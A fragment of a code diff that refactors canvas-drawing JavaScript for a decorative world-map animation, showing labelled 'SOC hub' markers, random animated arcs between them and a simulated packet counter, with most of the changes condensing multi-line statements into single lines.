     for (let y = step; y < h - step; y += step) {
-      const nx = x / w;
-      const ny = y / h;
-      if (isLand(nx, ny)) {
-        wCtx.fillStyle = 'rgba(210, 195, 205, 0.34)';
-        wCtx.beginPath();
-        wCtx.arc(x, y, 1.45, 0, Math.PI * 2);
-        wCtx.fill();
-      }
+      if (isLand(x / w, y / h)) { wCtx.fillStyle = 'rgba(210, 195, 205, 0.34)'; wCtx.beginPath(); wCtx.arc(x, y, 1.45, 0, Math.PI * 2); wCtx.fill(); }
     }
   }
-
   SOC_HUBS.forEach(hub => {
-    const hx = hub.x * w;
-    const hy = hub.y * h;
-    wCtx.fillStyle = '#ffaa00';
-    wCtx.beginPath();
-    wCtx.arc(hx, hy, 3.2, 0, Math.PI * 2);
-    wCtx.fill();
-
-    wCtx.strokeStyle = 'rgba(255, 170, 0, 0.4)';
-    wCtx.lineWidth = 1.2;
-    wCtx.beginPath();
-    wCtx.arc(hx, hy, 7.5, 0, Math.PI * 2);
-    wCtx.stroke();
-
-    wCtx.fillStyle = 'rgba(245, 237, 240, 0.82)';
-    wCtx.font = 'bold 10px Courier New, monospace';
-    wCtx.fillText(hub.name, hx + 10, hy + 3);
+    const hx = hub.x * w, hy = hub.y * h;
+    wCtx.fillStyle = '#ffaa00'; wCtx.beginPath(); wCtx.arc(hx, hy, 3.2, 0, Math.PI * 2); wCtx.fill();
+    wCtx.fillStyle = 'rgba(245, 237, 240, 0.82)'; wCtx.font = 'bold 10px Courier New, monospace'; wCtx.fillText(hub.name, hx + 10, hy + 3);
   });
-
   if (Math.random() < 0.09 && arcs.length < 10) {
-    spawnArc();
-    pktTotal += Math.floor(Math.random() * 5) + 1;
-    const pktEl = document.getElementById('pktcount');
-    if (pktEl) pktEl.textContent = pktTotal.toLocaleString();
+    const a = SOC_HUBS[Math.floor(Math.random() * SOC_HUBS.length)];
+    let b = SOC_HUBS[Math.floor(Math.random() * SOC_HUBS.length)];
+    if (a === b) b = SOC_HUBS[(SOC_HUBS.indexOf(a) + 1) % SOC_HUBS.length];
+    arcs.push({ x1: a.x, y1: a.y, x2: b.x, y2: b.y, progress: 0, speed: 0.015, color: Math.random() > 0.35 ? '#ffaa00' : '#ff2a4b' });
+    pktTotal += 3;
+    const pktEl = document.getElementById('pktcount'); if (pktEl) pktEl.textContent = pktTotal.toLocaleString();
   }
-
   arcs.forEach((arc, idx) => {
     arc.progress += arc.speed;
-    const sx = arc.x1 * w, sy = arc.y1 * h;
-    const ex = arc.x2 * w, ey = arc.y2 * h;
-    const mx = (sx + ex) / 2;
-    const my = Math.min(sy, ey) - 52;
-
+    const sx = arc.x1 * w, sy = arc.y1 * h, ex = arc.x2 * w, ey = arc.y2 * h, mx = (sx + ex) / 2, my = Math.min(sy, ey) - 52;
     wCtx.strokeStyle = arc.color === '#ffaa00' ? 'rgba(255, 170, 0, 0.45)' : 'rgba(255, 42, 75, 0.45)';
-    wCtx.lineWidth = 1.8;
-    wCtx.beginPath();
-    wCtx.moveTo(sx, sy);
-    wCtx.quadraticCurveTo(mx, my, ex, ey);
-    wCtx.stroke();
-
-    const t = Math.min(1, arc.progress);
-    const px = (1 - t) * (1 - t) * sx + 2 * (1 - t) * t * mx + t * t * ex;
-    const py = (1 - t) * (1 - t) * sy + 2 * (1 - t) * t * my + t * t * ey;
-
-    wCtx.fillStyle = '#ffffff';
-    wCtx.beginPath();
-    wCtx.arc(px, py, 3.2, 0, Math.PI * 2);
-    wCtx.fill();
-
+    wCtx.lineWidth = 1.8; wCtx.beginPath(); wCtx.moveTo(sx, sy); wCtx.quadraticCurveTo(mx, my, ex, ey); wCtx.stroke();
     if (arc.progress >= 1.15) arcs.splice(idx, 1);
   });
-
   requestAnimationFrame(drawWorldMap);
 }
 
-resizeCanvases();
-renderLobby();
-drawWorldMap();
-updateAndDrawOffice();
-updateAndDrawArcade();
+resizeCanvases(); renderLobby(); drawWorldMap(); animate3D(); updateAndDrawArcade();
 </script>
 </body>
 </html>
